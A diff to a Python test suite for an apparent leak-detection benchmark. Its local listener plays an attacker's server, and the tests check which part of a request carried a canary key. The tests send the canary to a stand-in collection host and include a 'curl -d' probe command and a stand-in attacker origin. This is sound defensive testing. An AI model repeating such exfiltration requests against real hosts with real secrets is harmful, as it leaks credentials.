@@ -1,5 +1,6 @@
 """leakbench's script set, the listener behind it, and what the tool's own log may hold."""
 import base64
+import dataclasses
 import http.client
 import json
 import os
@@ -253,7 +254,7 @@ class OnlyThisRunsRequests(unittest.TestCase):
         self.assertNotIn("planted", self.sink.text())
 
     def test_a_request_from_a_web_page_is_refused(self):
-        # a page in a browser always sends Origin (on a POST, and to another site); a probe never does
+        # a page in a browser sends Origin on a POST and on most requests to another site; a probe never does
         page = ("Origin", "http://evil.invalid")
         for origin in ("http://evil.invalid", "null", ""):
             self.assertEqual(self.ask([self.HOST, self.auth(), ("Origin", origin)]), 403, origin)
@@ -262,6 +263,44 @@ class OnlyThisRunsRequests(unittest.TestCase):
                                   "collect.leakbench.example:443", "CONNECT"), 403)
         self.assertNotIn("planted", self.sink.text())
         self.assertEqual(self.sink.refused(), 5)
+
+    def test_origin_null_and_an_empty_origin_are_refused_and_not_kept(self):
+        # a sandboxed iframe or a data: page sends "Origin: null": it counts as any other Origin
+        for origin in ("null", ""):
+            self.assertEqual(self.ask([self.HOST, self.auth(), ("Origin", origin)]), 403, repr(origin))
+            self.assertEqual(self.sink.requests(), [], repr(origin))
+        self.assertEqual(self.sink.refused(), 2)
+        self.assertIn("null", sandbox.Sink.__doc__)
+
+    def test_a_plain_get_from_a_page_is_refused_by_its_fetch_metadata(self):
+        # an <img> or a no-cors fetch sends no Origin, but a browser adds Sec-Fetch-Site to it
+        for site in ("cross-site", "same-site", "same-origin", "none", ""):
+            self.assertEqual(self.ask([self.HOST, self.auth(), ("Sec-Fetch-Site", site)], method="GET"), 403, site)
+            self.assertEqual(self.ask([self.HOST, ("Sec-Fetch-Site", site), ("Sec-Fetch-Mode", "no-cors")],
+                                      method="GET"), 403, site)            # not 407: no password asked for
+        self.assertEqual(self.ask([("Host", "collect.leakbench.example:443"), self.auth(),
+                                   ("Sec-Fetch-Site", "cross-site")], "collect.leakbench.example:443", "CONNECT"), 403)
+        self.assertNotIn("planted", self.sink.text())
+        self.assertEqual(self.sink.refused(), 11)                           # counted as refused, like Origin
+        self.assertEqual(self.ask([self.HOST, self.auth()], method="GET"), 200)   # a probe's GET is still taken
+
+    def test_the_passwords_are_compared_as_digests_of_one_length(self):
+        calls = []
+        real = sandbox.secrets.compare_digest
+
+        def compare(a, b):
+            calls.append((len(a), len(b)))
+            return real(a, b)
+        with mock.patch.object(sandbox.secrets, "compare_digest", compare):
+            for headers in ([self.HOST, self.auth()], [self.HOST, ("Proxy-Authorization", "Basic x")],
+                            [self.HOST, ("Proxy-Authorization", "Basic " + "y" * 500)], [self.HOST]):
+                self.ask(headers)
+        self.assertEqual(calls, [(32, 32)] * 4)
+        self.assertEqual(self.sink.refused(), 3)
+
+    def test_it_listens_on_this_computer_only(self):
+        self.assertEqual(self.sink.server.server_address[0], "127.0.0.1")
+        self.assertTrue(self.sink.proxy_url.endswith(f"@127.0.0.1:{self.sink.port}"))
 
     def test_a_plain_form_post_is_still_taken(self):
         # the listener plays the attacker's server: a form post (what `curl -d` sends) must count as sent
@@ -313,6 +352,79 @@ class OnlyThisRunsRequests(unittest.TestCase):
         finally:
             sbx.sink.close()
             sandbox.destroy(sbx)
+
+
+class WhatArrived(unittest.TestCase):
+    """For a sent probe: which part of a request carried the key, a placeholder that is not
+    the key, and nothing at all."""
+
+    def setUp(self):
+        self.probe = next(p for p in harness.load_scripts()[0] if p.check == "sent")
+        self.sbx = sandbox.with_sink(sandbox.build())
+        self.addCleanup(sandbox.destroy, self.sbx)
+        self.addCleanup(self.sbx.sink.close)
+
+    def send(self, path="/x", headers=(), body=b""):
+        sink = self.sbx.sink
+        user = sink.proxy_url.split("//")[1].split("@")[0]
+        conn = http.client.HTTPConnection("127.0.0.1", sink.port, timeout=5)
+        try:
+            conn.putrequest("POST", "http://collect.leakbench.example" + path, skip_host=True)
+            conn.putheader("Host", "collect.leakbench.example")
+            conn.putheader("Proxy-Authorization", "Basic " + base64.b64encode(user.encode()).decode())
+            for name, value in headers:
+                conn.putheader(name, value)
+            conn.putheader("Content-Length", str(len(body)))
+            conn.endheaders(body)
+            self.assertEqual(conn.getresponse().status, 200)
+        finally:
+            conn.close()
+
+    def run_with(self, sends, probe=None):
+        def execute(_run, _box):
+            for kw in sends:
+                self.send(**kw)
+            return True, "done", ""
+        with mock.patch.object(runner, "_execute", execute):
+            return runner.run_probe(probe or self.probe, self.sbx, profiles.get("none"), "none")
+
+    def test_the_part_that_carried_the_key_is_named(self):
+        c = self.sbx.canary
+        for sends, parts in (([{"path": "/x?k=" + c}], ["the address (query string)"]),
+                             ([{"path": "/u/" + c}], ["the address (path)"]),
+                             ([{"headers": [("Authorization", "Bearer " + c)]}], ["the Authorization header"]),
+                             ([{"body": ("k=" + c).encode()}], ["the body"]),
+                             ([{"body": c[::-1].encode()}], ["the body"]),                   # a disguise too
+                             ([{"path": "/x?a=" + c, "headers": [("X-Key", c)]}, {"body": c.encode()}],
+                              ["the address (query string)", "the X-Key header", "the body"])):
+            got = self.run_with(sends)
+            self.assertEqual((got.status, got.route), ("leaked", "sent"), parts)
+            self.assertEqual(list(got.carried_in), parts)
+            self.assertIn("canary arrived at the test listener, in " + ", ".join(parts), got.detail)
+            row = json.loads(json.dumps(report.script_json([got], [])))["results"][0]
+            self.assertEqual(row["carried_in"], parts)
+
+    def test_only_a_placeholder_is_never_a_leak(self):
+        placeholder = "sk_ph_openai_" + "Ab3dE5fG7hJ9kL1mN3pQ5rS7tU9vW1x"
+        got = self.run_with([{"headers": [("Authorization", "Bearer " + placeholder)]}])
+        self.assertNotEqual(got.status, "leaked")
+        self.assertEqual(got.status, "n/a")                                   # as before: nothing leaked here
+        self.assertIn("only a stuntkey placeholder (sk_ph_...) reached the listener, in the Authorization "
+                      "header; not the key", got.detail)
+        self.assertEqual(got.carried_in, ())
+
+    def test_nothing_reached_the_listener(self):
+        got = self.run_with([])
+        self.assertEqual((got.status, got.detail), ("n/a", "nothing reached the listener"))
+        real = dataclasses.replace(self.probe, run={"kind": "sh", "cmd": "curl -d x https://api.openai.com/v1/x"})
+        got = self.run_with([], real)
+        self.assertEqual(got.status, "n/a")
+        self.assertIn("nothing reached the listener (a program that ignores the proxy settings may have sent "
+                      "it to the real host, api.openai.com)", got.detail)
+
+    def test_a_request_without_the_key(self):
+        got = self.run_with([{"body": b"hello"}])
+        self.assertEqual((got.status, got.detail), ("n/a", "a request reached the listener, without the key"))
 
 
 class TheActivityLog(unittest.TestCase):
